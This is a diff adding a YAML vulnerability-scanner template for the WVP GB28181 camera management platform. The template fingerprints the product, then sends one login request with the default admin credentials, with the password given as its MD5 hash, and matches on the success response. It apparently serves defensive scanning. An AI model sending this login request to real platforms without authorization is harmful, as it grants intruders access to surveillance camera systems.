@@ -1,0 +1,90 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3200
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /api/user/login?username=admin&password=21232f297a57a5a743894a0e4a801fc3
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: contains(GetRespBody(0), "国标28181")
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: 国标28181
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: '"msg":"成功"'
+    Logic: and
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-798
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - weak-password
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: '[默认口令] GB28181摄像头管理平台WVP视频平台存在弱口令漏洞'
+    Description: |-
+      GB28181是中国国家标准中关于IP视频监控设备的标准之一。它规定了视频监控设备之间的通信协议和数据格式，以便实现设备之间的互联互通。GB28181摄像头管理平台则是用于管理和监控这些符合GB28181标准的摄像头设备的软件平台，GB28181摄像头管理平台在安防领域具有广泛的应用，可以用于监控各种场所，如公共交通、城市道路、企业园区等，提高了监控系统的整体效率和管理水平。WVWVP-GB28181摄像头管理平台存在弱口令，攻击者可利用此漏洞收集敏感信息，从而为下一步攻击做准备。
+      默认口令探测：第 1 步识别产品（响应含「国标28181」），识别通过才发送第 2 步登录；使用语料记载的口令对单次登录，成功判定见规则。非爆破行为。 依据：口令对 admin/admin 来自原文正文；请求形态逐字来自原文明文截图（截图取证：1716998795402 中可见 GET /api/user/login?username=admin&password=21232f297a57a5a743894a0e4a801fc3，password 参数为 admin 的MD5，逐字取自截图）；指纹=国标28181（原文 FOFA body="国标28181"）；成功判定=响应200且JSON
+      产品标识不在首页/登录页、登录响应特征变化或接口变更时漏报；响应回显登录名类判定在表单回显场景存在误报可能，命中后须人工复核。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: '[默认口令] body="国标28181"'
+  en:
+    Name: GB28181WVP Default Credential
+    Description: |-
+      Default-credential probe: step 1 fingerprints the product (the response must contain the product marker) and only then sends the single documented login; judged by the documented success signature. Not a brute force.
+      Misses when the marker is absent or the login response changes; username-echo judgments can false-positive on form echo — review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: GB28181WVP
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/sbtcussb246zdu62
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
